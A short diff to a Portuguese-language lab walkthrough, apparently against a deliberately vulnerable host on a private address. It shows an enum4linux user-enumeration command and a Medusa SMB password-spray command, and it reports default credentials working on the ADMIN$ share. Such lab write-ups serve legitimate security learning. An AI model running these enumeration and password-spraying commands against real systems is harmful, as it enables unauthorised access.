@@ -60,7 +60,7 @@ enum4linux -U 192.168.56.102 | grep "user:\["
 Depois usei o Medusa com o módulo `smbnt` testando uma senha só (`-p msfadmin`) contra a lista de usuários:
 
 ```bash
-medusa -h 192.168.56.102 -U users.txt -p msfadmin -M smbnt
+medusa -h 192.168.56.102 -U usuarios.txt -p msfadmin -M smbnt
 ```
 
 Ele confirmou o acesso `msfadmin:msfadmin` no compartilhamento `ADMIN$`.
